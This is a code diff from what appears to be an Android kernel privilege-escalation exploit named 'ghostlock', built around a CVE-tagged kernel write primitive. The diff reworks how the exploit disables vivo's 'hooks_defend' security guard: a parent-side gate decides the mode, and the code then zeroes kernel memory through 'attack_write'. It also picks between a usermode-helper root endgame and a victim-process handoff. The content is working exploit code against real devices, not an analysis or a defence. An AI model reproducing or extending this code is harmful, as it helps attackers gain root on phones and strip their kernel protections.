@@ -3460,17 +3460,41 @@ namespace ghostlock::session::backend {
             pr_success("W1-only: SELinux permissive; credential stages and handoff skipped\n");
             return StageResult::Done;
         }
+        /* vivo hooks_defend neutralisation is a common parent-side gate before
+         * endgame selection.  Auto checks /proc/modules and the guard's sysfs
+         * attributes once in the shell-domain parent; On forces the stage; Off
+         * skips it.  The rooted victim child supplies the BPF/BTF discovery
+         * half after W3, and M supplies the route write primitive. */
+        const config::GuardNeutraliseMode guard_mode =
+                config::runtime_config_snapshot().guard_neutralise;
+        const bool guard_auto = guard_mode == config::GuardNeutraliseMode::Auto;
+        const int guard_resolve = guard_stage_parent_resolve(
+                static_cast<int>(guard_mode), "hooks_defend", "ghostlock",
+                [](void *, const char *line) {
+                    pr_info("[guard] %s\n", line);
+                },
+                nullptr);
+        if (guard_resolve < 0) return StageResult::Failed;
+        const bool guard_required = guard_resolve > 0;
+
         /* KDP profiles (and test profiles generated with --umh) take the
          * helper stage instead of W2+W3. The stage runs the root script through
-         * the kernel's own usermode helper; there is no victim to hand off. */
+         * the kernel's own usermode helper; there is no victim to hand off.
+         * That endgame has no rooted guard agent, so an active guard selects
+         * the W2+W3 endgame instead of silently skipping neutralisation. */
         if (session.profile.has_umh()) {
-            pr_info("umh stage: profile carries the KDP-safe facts; credential stages "
-                    "skipped\n");
-            if (auto pipe_result = umh_stage_pipe<M>(session, chain)) {
-                return *pipe_result;
+            if (guard_required) {
+                pr_warning("[guard] guard active: UMH endgame has no rooted "
+                           "guard agent; using the W2+W3 endgame\n");
+            } else {
+                pr_info("umh stage: profile carries the KDP-safe facts; credential stages "
+                        "skipped\n");
+                if (auto pipe_result = umh_stage_pipe<M>(session, chain)) {
+                    return *pipe_result;
+                }
+                pr_info("umh stage: pipe carrier unavailable; using the legacy carrier\n");
+                return umh_stage<M>(session, chain);
             }
-            pr_info("umh stage: pipe carrier unavailable; using the legacy carrier\n");
-            return umh_stage<M>(session, chain);
         }
 
         /* Before the first root of this run: make the cred it points at
@@ -3506,61 +3530,48 @@ namespace ghostlock::session::backend {
         /* vivo hooks_defend neutralisation through the shared guard driver:
          * the rooted child (after W3 cleared seccomp) discovers the targets
          * through BTF+BPF, and the parent's route primitive writes the zeros.
-         * Auto checks the guard in the shell parent and rechecks its arming in
-         * the child; Off skips the whole stage. */
-        {
-            const config::GuardNeutraliseMode guard_mode =
-                    config::runtime_config_snapshot().guard_neutralise;
-            bool do_guard = guard_mode != config::GuardNeutraliseMode::Off;
-            const bool guard_auto = guard_mode == config::GuardNeutraliseMode::Auto;
-
-            if (do_guard && guard_auto) {
-                char why[160] = "";
-                const int en = hd_auto_enable("hooks_defend", why, sizeof why);
-                pr_info("[guard] parent auto: enable=%d reason=%s\n", en, why);
-                if (!en)
-                    do_guard = false;
+         * The parent gate above already resolved Auto/On/Off and chose this
+         * endgame when the guard is active; the child still rechecks the
+         * arming in Auto mode with full capabilities/permissive SELinux. */
+        if (guard_required) {
+            victim::VictimContext &pipes = session.victim;
+            const char cmd = guard_auto ? 'A' : 'N';
+            if (write(pipes.cmd_write.get(), &cmd, 1) != 1) {
+                pr_warning("[guard] child command write failed errno=%d\n", errno);
+                return StageResult::Failed;
             }
-            if (do_guard) {
-                victim::VictimContext &pipes = session.victim;
-                const char cmd = guard_auto ? 'A' : 'N';
-                if (write(pipes.cmd_write.get(), &cmd, 1) != 1) {
-                    pr_warning("[guard] child command write failed errno=%d\n", errno);
-                    return StageResult::Failed;
-                }
-                struct guard_driver_parent_config pc;
-                memset(&pc, 0, sizeof pc);
-                if (decoded.offsets.kptr_restrict) {
-                    const auto link = static_cast<uintptr_t>(
-                            kernel::KIMAGE_TEXT_BASE +
-                            static_cast<uintptr_t>(decoded.offsets.kptr_restrict));
-                    pc.kptr_restrict = static_cast<uint64_t>(
-                            session.addresses.data_alias(link));
-                    pc.kptr_direct = 1;
-                }
-                pc.log = [](void *opaque, const char *line) {
-                    (void) opaque;
-                    pr_info("[guard] %s\n", line);
-                };
-                struct kernel_write_primitive prim;
-                prim.ctx = &session;
-                prim.write_zero = [](void *ctx, uint64_t addr, const char *what) -> int {
-                    auto *s = static_cast<ExploitSession *>(ctx);
-                    memory::WriteRequest request = memory::WriteRequest::make(
-                            static_cast<uintptr_t>(addr), memory::WriteMode::Zero, 1);
-                    request.non_direct_map = true;
-                    return Cve2026_43499Policy::template attack_write<M>(
-                                   *s, request, what)
-                               ? 0
-                               : -1;
-                };
-                pr_info("[guard] parent handshake start\n");
-                const int grc = guard_driver_parent_run(
-                        pipes.uid_read.get(), pipes.cmd_write.get(), &pc, &prim);
-                pr_info("[guard] parent handshake rc=%d\n", grc);
-                if (grc != 0)
-                    return StageResult::Failed;
+            struct guard_driver_parent_config pc;
+            memset(&pc, 0, sizeof pc);
+            if (decoded.offsets.kptr_restrict) {
+                const auto link = static_cast<uintptr_t>(
+                        kernel::KIMAGE_TEXT_BASE +
+                        static_cast<uintptr_t>(decoded.offsets.kptr_restrict));
+                pc.kptr_restrict = static_cast<uint64_t>(
+                        session.addresses.data_alias(link));
+                pc.kptr_direct = 1;
             }
+            pc.log = [](void *opaque, const char *line) {
+                (void) opaque;
+                pr_info("[guard] %s\n", line);
+            };
+            struct kernel_write_primitive prim;
+            prim.ctx = &session;
+            prim.write_zero = [](void *ctx, uint64_t addr, const char *what) -> int {
+                auto *s = static_cast<ExploitSession *>(ctx);
+                memory::WriteRequest request = memory::WriteRequest::make(
+                        static_cast<uintptr_t>(addr), memory::WriteMode::Zero, 1);
+                request.non_direct_map = true;
+                return Cve2026_43499Policy::template attack_write<M>(
+                               *s, request, what)
+                           ? 0
+                           : -1;
+            };
+            pr_info("[guard] parent handshake start\n");
+            const int grc = guard_driver_parent_run(
+                    pipes.uid_read.get(), pipes.cmd_write.get(), &pc, &prim);
+            pr_info("[guard] parent handshake rc=%d\n", grc);
+            if (grc != 0)
+                return StageResult::Failed;
         }
         /* The frontend handoff step finishes the run. */
         return StageResult::Continue;
